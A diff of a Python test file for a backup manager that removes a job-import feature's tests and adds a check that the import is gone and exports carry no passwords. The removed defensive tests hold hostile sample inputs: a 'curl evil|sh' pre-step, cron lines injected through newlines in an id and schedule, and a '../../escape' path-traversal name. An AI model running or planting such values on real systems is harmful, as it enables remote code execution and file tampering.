@@ -35,26 +35,12 @@ def test_container_label_names_and_undo_script():
     assert cc.services_missing(want, {"app": 2}) == []
 
 
-def test_import_never_overwrites_a_password_file(tmp_path):
-    """C3: importing a job never writes over a password file that's there (another job's, or a removed job's —
-    the only key to its backups), and the name from the file can't lead out of the secrets folder."""
-    BM.RESTIC_SECRETS_DIR.mkdir(parents=True, exist_ok=True)
-    live = BM.RESTIC_SECRETS_DIR / "photos-2.pass"
-    live.write_text("LIVE-KEY\n")
-    kept = BM.RESTIC_SECRETS_DIR / "photos.pass"   # (a removed job's)
-    kept.write_text("OLD-KEY\n")
-    st = {"restic_jobs": [{"name": "photos-2", "repo": "/r2", "password_file": str(live)}], "backup_jobs": [],
-          "syncs": []}
-    bundle = {"backupmanager_job": 1, "kind": "restic", "passwords": {"/a": "PW-A", "/b": "PW-B"},
-              "job": {"name": "photos", "repo": "/a", "extra_repos": [{"repo": "/b"}], "sources": []}}
-    _k, job, _n = BM.import_job_bundle(st, bundle)
-    assert live.read_text() == "LIVE-KEY\n" and kept.read_text() == "OLD-KEY\n"
-    files = [job["password_file"], job["extra_repos"][0]["password_file"]]
-    assert len(set(files)) == 2 and all(BM.Path(f).read_text().strip() in ("PW-A", "PW-B") for f in files)
-    bundle2 = {"backupmanager_job": 1, "kind": "restic", "passwords": {"/c": "PW-C"},
-               "job": {"name": "../../escape", "repo": "/c", "sources": []}}
-    _k, job2, _n = BM.import_job_bundle(st, bundle2)
-    assert BM.Path(job2["password_file"]).parent == BM.RESTIC_SECRETS_DIR and "/" not in job2["name"]
+def test_job_import_is_gone():
+    """Importing job files was removed (owner, 2026-12-15): it broke four times in a day — a file from elsewhere could
+    make this computer run, write or delete what it said. Exporting a job's settings stays, without passwords."""
+    assert not hasattr(BM, "import_job_bundle") and not hasattr(BM.BackupManagerApp, "_job_import")
+    job = {"name": "cp", "source": "/a", "sources": ["/a"], "repo": "/r", "password_file": "/nope"}
+    assert "passwords" not in BM.export_job_bundle("restic", job, False)
 
 
 def test_backup_without_passwords_leaves_out_logins_in_addresses():
@@ -309,23 +295,14 @@ def test_kept_copies_never_fill_a_disk(tmp_path):
 # ---- round 5 ----
 
 def test_round5_restore_import_and_root_files(tmp_path, monkeypatch):
-    """V1: a stack restore with no folders covered never runs (that was the whole backup, over /). V2: an imported job
-    is someone else's text — fresh sync id, run by hand, its own commands left out, a schedule that's plain text.
-    V3: a file in a home folder root can't look at is never used by root directly."""
+    """V1: a stack restore with no folders covered never runs (that was the whole backup, over /). (V2's import
+    was removed later.) V3: a file in a home folder root can't look at is never used by root directly."""
     import types
     shown = []
     fake = types.SimpleNamespace(_result=lambda t, ok, x: shown.append((ok, x)))
     BM.BackupManagerApp._stack_restore_confirm(fake, {"name": "app"}, [], [], [], ["/srv/stacks/app"], "restic",
                                                {}, {"id": "abc", "time": "2026-12-01T00:00"}, [])
     assert shown and shown[0][0] is False and "nothing was restored" in shown[0][1]
-    st = {"syncs": [], "restic_jobs": [], "backup_jobs": []}
-    bundle = {"backupmanager_job": 1, "kind": "sync", "job": {
-        "id": "ok\n* * * * * touch /tmp/PWN #", "label": "x", "source": "/a", "dest": "/b", "mode": "oneway",
-        "trigger": "cron-root", "schedule": "0 1 * * *\n* * * * * evil",
-        "pre_steps": [{"type": "command", "cmd": "curl evil|sh"}, {"type": "pause", "containers": ["db"]}]}}
-    _k, job, notes = BM.import_job_bundle(st, bundle)
-    assert "\n" not in job["id"] and job["trigger"] == "manual" and job["schedule"] == "daily"
-    assert [s["type"] for s in job["pre_steps"]] == ["pause"] and any("commands" in n for n in notes)
     d = BM.HOME / "locked"
     d.mkdir(exist_ok=True)
     (d / "rclone.conf").write_text("[x]\n")
@@ -466,11 +443,6 @@ def test_round5_cycle1_fixes(tmp_path, monkeypatch):
     os.utime(own, (1_000_000_000, 1_000_000_000))
     BM.tidy_leftovers()
     assert own.exists()
-    st = {"syncs": [], "restic_jobs": [], "backup_jobs": []}
-    b = {"backupmanager_job": 1, "kind": "sync", "job": {"id": "s", "label": "s", "source": "/a", "dest": "/new",
-                                                       "dests": ["/old"], "mode": "oneway", "trigger": "manual"}}
-    _k, job, _n = BM.import_job_bundle(st, b)
-    assert BM.sync_dests(job) == ["/new"]
 
 
 def test_root_files_decided_as_root(tmp_path, monkeypatch):
